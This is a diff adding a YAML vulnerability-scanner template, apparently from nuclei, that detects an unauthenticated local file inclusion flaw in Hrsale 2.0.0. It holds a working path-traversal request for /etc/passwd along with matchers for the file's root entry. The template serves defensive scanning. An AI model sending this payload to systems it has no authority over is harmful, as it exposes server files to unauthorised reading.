@@ -1,0 +1,31 @@
+id: hrsale-unauthenticated-lfi
+name: Hrsale 2.0.0 - Local File Inclusion
+author: 0x_Akoko
+severity: high
+description: Hrsale 2.0.0 is vulnerable to local file inclusion. This exploit allow you to download any readable file from server without permission and login session
+tags:
+- hrsale
+- lfi
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/48920
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /download?type=files&filename=../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: status
+    status:
+    - 200
